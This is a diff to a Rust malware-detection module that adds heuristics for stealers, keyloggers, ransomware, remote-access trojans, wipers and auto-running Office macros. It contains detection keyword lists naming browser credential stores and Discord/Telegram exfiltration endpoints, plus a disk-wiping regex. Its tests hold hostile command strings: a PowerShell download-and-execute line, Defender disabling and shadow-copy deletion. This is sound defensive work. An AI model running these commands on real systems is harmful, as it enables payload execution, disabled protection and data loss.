@@ -2,6 +2,7 @@
 //! hides, and the words that only a miner, a downloader or a locker has a reason to hold. A sign is a reason to look, not a
 //! proof: each one says what was seen, and `Weight::Bad` is kept for what has no honest explanation.
 
+use super::threat::Threat;
 use serde::Serialize;
 use std::fs::File;
 use std::io::{Read, Seek, SeekFrom};
@@ -20,9 +21,19 @@ pub enum Weight {
 pub struct Sign {
     pub weight: Weight,
     pub text: String,
+    /// It is what it says, whoever signed it.
+    pub sure: bool,
+    /// The kind of thing that does this.
+    pub threat: Option<Threat>,
 }
 pub fn sign(weight: Weight, text: impl Into<String>) -> Sign {
-    Sign { weight, text: text.into() }
+    Sign { weight, text: text.into(), sure: false, threat: None }
+}
+fn does(threat: Threat, text: impl Into<String>) -> Sign {
+    Sign { weight: Weight::Bad, text: text.into(), sure: false, threat: Some(threat) }
+}
+fn certain(text: impl Into<String>) -> Sign {
+    Sign { weight: Weight::Bad, text: text.into(), sure: true, threat: None }
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -67,8 +78,18 @@ const SHIELD: &[&[u8]] = words![b"-disablerealtimemonitoring", b"add-mppreferenc
 const FETCH: &[&[u8]] = words![b"downloadstring(", b"downloadfile(", b"downloaddata(", b"invoke-webrequest", b"start-bitstransfer", b"-urlcache", b"bitsadmin", b"msxml2.xmlhttp", b"winhttp.winhttprequest", b"adodb.stream"];
 const SECRET: &[&[u8]] = words![b"-encodedcommand", b" -enc ", b" -e jab", b"frombase64string(", b"-windowstyle hidden", b"-w hidden", b"-w 1 "];
 const RUN: &[&[u8]] = words![b"invoke-expression", b"iex(", b"iex ", b"| iex", b"start-process", b"wscript.shell", b"shell.application", b".invoke("];
-const THIEF: &[&[u8]] = words![b"\\login data", b"\\local state", b"discord.com/api/webhooks", b"api.telegram.org/bot", b"\\leveldb"];
+/// Where browsers keep what they know of you, and the roads on which it is carried away.
+const SECRETS: &[&[u8]] = words![b"login data", b"local state", b"logins.json", b"key4.db", b"\\leveldb", b"wallet.dat", b"web data"];
+const ROADS: &[&[u8]] = words![b"discord.com/api/webhooks/", b"discordapp.com/api/webhooks/", b"api.telegram.org/bot"];
+const KEYS: &[&[u8]] = words![b"getasynckeystate", b"setwindowshookex", b"pynput", b"getkeyboardstate"];
+const KEPT: &[&[u8]] = words![b"[backspace]", b"[back]", b"keylog", b"[capslock]"];
+const NOTE: &[&[u8]] = words![b"files have been encrypted", b"files are encrypted", b"decrypt your files", b"restore your files", b"recover your files"];
+const PAY: &[&[u8]] = words![b".onion", b"bitcoin", b"monero", b" btc"];
+const RATS: &[&[u8]] = words![b"asyncrat", b"njrat", b"xworm", b"dcrat", b"darkcomet", b"nanocore", b"quasarrat", b"venomrat"];
+const STAY: &[&[u8]] = words![b"schtasks /create", b"/create /sc ", b"currentversion\\run"];
 
+/// Words that start a macro by itself, and what an honest one has no need of.
+const OPENS: &[&str] = &["autoopen", "auto_open", "document_open", "workbook_open", "autoexec", "document_close"];
 const PROGRAMS: &[&str] = &["exe", "scr", "com", "pif", "cpl"];
 const SCRIPTS: &[&str] = &["bat", "cmd", "ps1", "psm1", "vbs", "vbe", "js", "jse", "wsf", "wsh", "hta", "sh", "reg", "py", "jar"];
 /// What a person opens without a thought.
@@ -117,7 +138,8 @@ pub fn by_name(name: &str) -> Vec<Sign> {
     let parts: Vec<&str> = name.rsplitn(3, '.').collect();
     if let [last, before, _] = parts[..] {
         let (last, before) = (last.trim().to_ascii_lowercase(), before.trim().to_ascii_lowercase());
-        if (PROGRAMS.contains(&last.as_str()) || SCRIPTS.contains(&last.as_str()) || last == "lnk") && HARMLESS.contains(&before.as_str()) {
+        // "index.html.js" and "report.docx.lnk" are what programmers and Windows itself write every day.
+        if (PROGRAMS.contains(&last.as_str()) || ["bat", "cmd", "vbs", "vbe", "hta", "wsf", "jse"].contains(&last.as_str())) && HARMLESS.contains(&before.as_str()) && !["zip", "rar", "html", "csv", "txt"].contains(&before.as_str()) {
             out.push(sign(Weight::Bad, format!("It pretends to be a .{before}, but it is a .{last} that runs when it is opened")));
         }
     }
@@ -170,7 +192,7 @@ pub fn look(path: &Path, name: &str, many: bool) -> std::io::Result<Look> {
     let (kind, label) = kind_of(&raw, &e);
     let low = readable(&raw);
     if raw.len() < 200 && find(&low, &open_word(TRIAL[0])) {
-        signs.push(sign(Weight::Bad, "It is the EICAR test file: harmless, made to see whether scanners are awake"));
+        signs.push(certain("It is the EICAR test file: harmless, made to see whether scanners are awake"));
     }
     if kind == Kind::Program {
         if HARMLESS.contains(&e.as_str()) {
@@ -180,11 +202,16 @@ pub fn look(path: &Path, name: &str, many: bool) -> std::io::Result<Look> {
     }
     if kind.acts() {
         let (pool, miner) = (holds(&low, POOL), holds(&low, MINER));
-        if pool > 0 && miner > 0 || miner > 2 {
-            signs.push(sign(Weight::Odd, "It holds the words of a program that mines coins. If you did not install a miner, this is one"));
+        if pool > 0 && miner > 1 && kind == Kind::Program {
+            signs.push(does(Threat::Miner, "It is a program that mines coins. If you did not put it there yourself, somebody earns with your computer"));
+        } else if pool > 0 && miner > 0 && kind == Kind::Script && low.len() < 60_000 {
+            signs.push(does(Threat::Miner, "It starts a program that mines coins for somebody"));
         } else if pool > 0 {
             signs.push(sign(Weight::Odd, "It can talk to a pool where coins are mined"));
         }
+    }
+    if matches!(kind, Kind::Program | Kind::Script) {
+        behaviour(&low, kind, &mut signs);
     }
     if matches!(kind, Kind::Script | Kind::Shortcut) {
         script(&low, kind, &mut signs);
@@ -197,7 +224,7 @@ pub fn look(path: &Path, name: &str, many: bool) -> std::io::Result<Look> {
             if find(&low, b"/launch") {
                 signs.push(sign(Weight::Odd, "This PDF can ask to start a program"));
             } else if acts && find(&low, b"/javascript") {
-                signs.push(sign(Weight::Odd, "This PDF runs a script when it is opened"));
+                signs.push(sign(Weight::Note, "This PDF runs a script when it is opened"));
             }
             if find(&low, b"/embeddedfile") {
                 signs.push(sign(Weight::Note, "There are files attached inside it"));
@@ -244,25 +271,140 @@ fn program(raw: &[u8], signs: &mut Vec<Sign>) {
         signs.push(sign(Weight::Note, "It is packed with UPX, which makes it smaller and harder to look into"));
     }
     if names.iter().any(|s| [".themida", ".winlice", ".vmp0", ".vmp1", ".enigma1", ".aspack", ".mpress1", ".petite"].contains(&s.as_str())) {
-        signs.push(sign(Weight::Odd, "It is wrapped so that nobody can look inside. Games do that against cheaters, viruses against scanners"));
+        signs.push(sign(Weight::Note, "It is wrapped so that nobody can look inside. Games do that against cheaters, viruses against scanners"));
     }
 }
 
+/// Two or three things that only make sense together. Each alone is in honest programs as well: a browser reads its own passwords,
+/// a game hears the keys, a bot writes to Discord.
+fn behaviour(low: &[u8], kind: Kind, signs: &mut Vec<Sign>) {
+    // A page of a programmer that talks about all this is long; what does it is short.
+    if kind == Kind::Script && low.len() > 400_000 {
+        return;
+    }
+    let road = holds(low, ROADS) > 0;
+    if road && holds(low, SECRETS) > 1 {
+        signs.push(does(Threat::Stealer, "It opens the place where browsers keep passwords, and sends what it finds to somebody's chat"));
+    }
+    if holds(low, KEYS) > 0 && holds(low, KEPT) > 0 && (road || ["smtp.gmail.com", "smtp.office365.com", "smtp.yandex", "smtp.zoho", "smtp.mail"].iter().any(|w| find(low, w.as_bytes()))) {
+        signs.push(does(Threat::Keylogger, "It writes down the keys you press and sends them away"));
+    }
+    if holds(low, NOTE) > 0 && holds(low, PAY) > 0 && (holds(low, LOCKER) > 0 || holds(low, NOTE) > 1) {
+        signs.push(does(Threat::Ransomware, "It holds the letter that asks for money to give your files back"));
+    }
+    // Who lists them all is a scanner, not one of them.
+    if (1..3).contains(&holds(low, RATS)) && holds(low, STAY) > 0 {
+        signs.push(does(Threat::Rat, "It lets somebody else steer this computer from far away, and comes back at every start"));
+    }
+}
+
+static WIPES: std::sync::LazyLock<regex::bytes::Regex> = std::sync::LazyLock::new(|| {
+    let s = |h: &[u8]| String::from_utf8(open_word(h)).unwrap_or_default();
+    let w: &[&[u8]] = words![b"(?m)^\\s*@?(?:rd|rmdir)\\s+(?:/s\\s*/q|/q\\s*/s)\\s+\"?(?:c:|%systemdrive%)\\\\?(?:windows|users)?\\\\?\"?\\s*(?:\\r|$|>|&)|^\\s*@?format\\s+c:\\s*/|^\\s*@?del\\s+(?:/[fsq]\\s*){2,}\"?(?:c:|%systemdrive%)\\\\(?:windows\\\\system32\\\\)?\\*"];
+    regex::bytes::Regex::new(&s(w[0])).expect("a pattern of ours")
+});
+
+/// A macro is packed inside the document, in pieces that point back into what came before (MS-OVBA 2.4.1).
+fn unpacked(b: &[u8]) -> Vec<u8> {
+    let mut out = Vec::new();
+    if b.first() != Some(&1) {
+        return out;
+    }
+    let mut at = 1;
+    while at + 2 <= b.len() && out.len() < 4_000_000 {
+        let head = u16::from_le_bytes([b[at], b[at + 1]]);
+        let end = (at + (head & 0x0FFF) as usize + 3).min(b.len());
+        at += 2;
+        let from = out.len();
+        if head & 0x8000 == 0 {
+            out.extend_from_slice(&b[at..end.min(at + 4096)]);
+            at = end;
+            continue;
+        }
+        while at < end {
+            let flags = b[at];
+            at += 1;
+            for bit in 0..8 {
+                if at >= end {
+                    break;
+                }
+                if flags >> bit & 1 == 0 {
+                    out.push(b[at]);
+                    at += 1;
+                } else if at + 2 <= end {
+                    let t = u16::from_le_bytes([b[at], b[at + 1]]) as usize;
+                    at += 2;
+                    let had = out.len() - from;
+                    let bits = (usize::BITS - had.saturating_sub(1).leading_zeros()).max(4) as usize;
+                    let (back, long) = ((t >> (16 - bits)) + 1, (t & (0xFFFF >> bits)) + 3);
+                    if back > had {
+                        return out;
+                    }
+                    for _ in 0..long {
+                        out.push(out[out.len() - back]);
+                    }
+                } else {
+                    at = end;
+                }
+            }
+        }
+    }
+    out
+}
+/// The words of every macro in a document, in small letters.
+fn macros_of(path: &Path, raw: &[u8]) -> Vec<u8> {
+    let bin = if raw.starts_with(b"PK") {
+        let Some(mut z) = File::open(path).ok().and_then(|f| zip::ZipArchive::new(f).ok()) else { return vec![] };
+        let Some(i) = (0..z.len().min(5000)).find(|i| z.by_index_raw(*i).ok().and_then(|f| f.name().ok().map(|n| n.to_ascii_lowercase().ends_with("vbaproject.bin"))).unwrap_or(false)) else { return vec![] };
+        let mut b = Vec::new();
+        if z.by_index(i).ok().map(|f| f.take(20_000_000).read_to_end(&mut b)).is_none() { return vec![]; }
+        b
+    } else {
+        raw.to_vec()
+    };
+    let Ok(mut c) = cfb::CompoundFile::open(std::io::Cursor::new(bin)) else { return vec![] };
+    let all: Vec<_> = c.walk().filter(|e| e.is_stream() && e.len() < 20_000_000).map(|e| e.path().to_path_buf()).collect();
+    let mut out = Vec::new();
+    for p in all {
+        let mut b = Vec::new();
+        if c.open_stream(&p).and_then(|mut s| s.read_to_end(&mut b)).is_err() { continue; }
+        // The packed words begin with "Attribute", whose first letters lie bare three bytes in.
+        for i in 3..b.len().saturating_sub(9) {
+            if &b[i..i + 8] == b"Attribut" && b[i - 3 - usize::from(b[i - 1] == 0 && i > 3)] == 1 {
+                let from = i - 3 - usize::from(b[i - 1] == 0 && i > 3);
+                out.extend(unpacked(&b[from..]).to_ascii_lowercase());
+                out.push(b'\n');
+                break;
+            }
+        }
+    }
+    out
+}
+
 fn script(low: &[u8], kind: Kind, signs: &mut Vec<Sign>) {
-    if holds(low, LOCKER) > 0 {
-        signs.push(sign(Weight::Bad, "It deletes the copies Windows keeps for bad days, as programs that lock your files for money do first"));
-    }
-    if holds(low, SHIELD) > 0 {
-        signs.push(sign(Weight::Bad, "It switches off parts of Windows Defender"));
-    }
+    let (locker, shield) = (holds(low, LOCKER) > 0, holds(low, SHIELD) > 0);
     let (fetch, secret, run) = (holds(low, FETCH) > 0 || find(low, b"mshta http"), holds(low, SECRET) > 0, holds(low, RUN) > 0);
-    if fetch && (run || secret) || secret && run {
-        signs.push(sign(if kind == Kind::Shortcut || fetch && secret { Weight::Bad } else { Weight::Odd }, "It takes something from the internet and runs it, or hides what it runs"));
-    } else if secret {
-        signs.push(sign(Weight::Odd, "It hides what it runs"));
+    // Setups, tools that clean Windows and scripts of programmers do one of these. All at once, in something short, nobody does.
+    let short = low.len() < 200_000;
+    if short && (locker && shield || (locker || shield) && fetch && (run || secret) || kind == Kind::Shortcut && fetch && secret) {
+        signs.push(does(Threat::Downloader, "It takes the protection of Windows away, or fetches something from the internet and hides that it runs it"));
+        return;
     }
-    if holds(low, THIEF) > 0 {
-        signs.push(sign(Weight::Odd, "It reads where browsers keep passwords, or sends things to a chat"));
+    if locker {
+        signs.push(sign(Weight::Odd, "It deletes the copies Windows keeps for bad days. Tools that make room do that, and programs that lock your files"));
+    }
+    if shield {
+        signs.push(sign(Weight::Odd, "It switches off parts of Windows Defender"));
+    }
+    if fetch && run && secret {
+        signs.push(sign(Weight::Odd, "It takes something from the internet, runs it and does not show it"));
+    } else if fetch && run && kind == Kind::Shortcut {
+        signs.push(sign(Weight::Odd, "This shortcut takes something from the internet and runs it"));
+    } else if secret && kind == Kind::Shortcut {
+        signs.push(sign(Weight::Odd, "This shortcut hides what it runs"));
+    }
+    if short && WIPES.is_match(low) {
+        signs.push(does(Threat::Wiper, "It deletes everything on the disk of Windows"));
     }
 }
 
@@ -273,10 +415,14 @@ fn office(path: &Path, raw: &[u8], e: &str, signs: &mut Vec<Sign>) {
         let wide: Vec<u8> = "_VBA_PROJECT".encode_utf16().flat_map(u16::to_le_bytes).collect();
         raw.windows(wide.len()).any(|w| w == wide)
     };
-    if macros && matches!(e, "docx" | "xlsx" | "pptx") {
+    let text = if macros { macros_of(path, raw) } else { vec![] };
+    let (opens, fetch, run) = (OPENS.iter().any(|w| find(&text, w.as_bytes())), holds(&text, FETCH) > 0 || find(&text, b"urldownloadtofile"), holds(&text, RUN) > 0 || find(&text, b"powershell") || find(&text, b"shell(") || find(&text, b"shell "));
+    if opens && fetch && run {
+        signs.push(does(Threat::Macro, "Its macro starts by itself, takes something from the internet and runs it"));
+    } else if macros && matches!(e, "docx" | "xlsx" | "pptx") {
         signs.push(sign(Weight::Bad, format!("It holds macros, which a .{e} never does")));
     } else if macros {
-        signs.push(sign(Weight::Odd, "It holds macros: small programs. Do not allow them unless you know who wrote them"));
+        signs.push(sign(Weight::Note, "It holds macros: small programs. Do not allow them unless you know who wrote them"));
     }
 }
 
@@ -328,7 +474,7 @@ mod tests {
     fn what_hides_behind_a_name() {
         assert_eq!(by_name("invoice.pdf.exe")[0].weight, Weight::Bad);
         assert_eq!(by_name("photo\u{202E}gpj.exe")[0].weight, Weight::Bad);
-        for good in ["setup.exe", "NEXUS 1.0.0.82 Setup.exe", "archive.tar.gz", "jquery.min.js", "my.holiday.photo.jpg", "a.b.exe", "report.docx"] {
+        for good in ["setup.exe", "NEXUS 1.0.0.82 Setup.exe", "archive.tar.gz", "jquery.min.js", "my.holiday.photo.jpg", "a.b.exe", "report.docx", "report.docx.lnk", "index.html.js", "data.csv.py", "backup.zip.bat"] {
             assert!(by_name(good).is_empty(), "{good}");
         }
     }
@@ -341,8 +487,8 @@ mod tests {
         assert_eq!(worst(&seen("holiday.jpg", &exe(b".text", b""))), Some(Weight::Bad));
         assert_eq!(seen("setup.exe", &exe(b".text", b"hello")).signs, []);
         assert_eq!(worst(&seen("setup.exe", &exe(b"UPX0", b""))), Some(Weight::Note));
-        assert_eq!(worst(&seen("game.exe", &exe(b".vmp0", b""))), Some(Weight::Odd));
-        let miner: Vec<u8> = [open_word(POOL[0]), b"pool.example:3333 ".to_vec(), open_word(MINER[0])].concat();
+        assert_eq!(worst(&seen("game.exe", &exe(b".vmp0", b""))), Some(Weight::Note));
+        let miner: Vec<u8> = [open_word(POOL[0]), b"pool.example:3333 ".to_vec(), open_word(MINER[0]), b" ".to_vec(), open_word(MINER[2])].concat();
         assert!(seen("helper.exe", &exe(b".text", &miner)).signs[0].text.contains("mines coins"));
         let wide: Vec<u8> = String::from_utf8(miner.clone()).unwrap().encode_utf16().flat_map(u16::to_le_bytes).collect();
         assert!(seen("helper.exe", &exe(b".text", &wide)).signs[0].text.contains("mines coins"), "also in the letters of Windows");
@@ -350,9 +496,11 @@ mod tests {
         assert_eq!(seen("about.txt", &miner).signs, []);
 
         let w = |l: &[&[u8]], i: usize| String::from_utf8(open_word(l[i])).unwrap();
-        assert_eq!(worst(&seen("a.ps1", format!("IEX (New-Object Net.WebClient).{}'http://x')  {}", w(FETCH, 0), w(SECRET, 0)).as_bytes())), Some(Weight::Bad));
-        assert_eq!(worst(&seen("a.bat", format!("vssadmin {} /all /quiet", w(LOCKER, 0)).as_bytes())), Some(Weight::Bad));
-        assert_eq!(worst(&seen("a.ps1", format!("Set-MpPreference {} $true", w(SHIELD, 0)).as_bytes())), Some(Weight::Bad));
+        assert_eq!(worst(&seen("a.ps1", format!("IEX (New-Object Net.WebClient).{}'http://x')  {}", w(FETCH, 0), w(SECRET, 0)).as_bytes())), Some(Weight::Odd));
+        assert_eq!(worst(&seen("a.ps1", format!("Set-MpPreference {} $true; IEX (New-Object Net.WebClient).{}'http://x')", w(SHIELD, 0), w(FETCH, 0)).as_bytes())), Some(Weight::Bad));
+        assert_eq!(seen("install.ps1", b"iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))").signs, [], "the line everybody copies");
+        assert_eq!(worst(&seen("a.bat", format!("vssadmin {} /all /quiet", w(LOCKER, 0)).as_bytes())), Some(Weight::Odd));
+        assert_eq!(worst(&seen("a.ps1", format!("Set-MpPreference {} $true", w(SHIELD, 0)).as_bytes())), Some(Weight::Odd));
         for good in ["@echo off\r\ncd /d %~dp0\r\nnode server.js\r\npause", "Get-ChildItem | Sort-Object Length", "#!/bin/bash\ncurl -O https://example.com/a.zip\n"] {
             assert_eq!(seen("run.bat", good.as_bytes()).signs, [], "{good}");
         }
@@ -374,13 +522,13 @@ mod tests {
     #[test]
     fn documents_and_archives() {
         let m: &[(&str, &[u8])] = &[("word/document.xml", b"<a/>"), ("word/vbaProject.bin", b"x")];
-        assert_eq!(worst(&seen("a.docm", &zip_of(m, false))), Some(Weight::Odd));
+        assert_eq!(worst(&seen("a.docm", &zip_of(m, false))), Some(Weight::Note));
         assert_eq!(worst(&seen("a.docx", &zip_of(m, false))), Some(Weight::Bad));
         assert_eq!(seen("a.docx", &zip_of(&m[..1], false)).signs, []);
         assert!(seen("a.zip", &zip_of(&[("docs/bill.pdf.exe", b"MZ")], false)).signs[0].text.contains("bill.pdf.exe"));
         assert_eq!(worst(&seen("a.zip", &zip_of(&[("setup.exe", b"MZ")], true))), Some(Weight::Odd));
         assert_eq!(seen("a.zip", &zip_of(&[("setup.exe", b"MZ")], false)).signs, []);
-        assert_eq!(worst(&seen("a.pdf", b"%PDF-1.7 /OpenAction << /S /JavaScript >>")), Some(Weight::Odd));
+        assert_eq!(worst(&seen("a.pdf", b"%PDF-1.7 /OpenAction << /S /JavaScript >>")), Some(Weight::Note));
         assert_eq!(seen("a.pdf", b"%PDF-1.7 hello").signs, []);
     }
 }
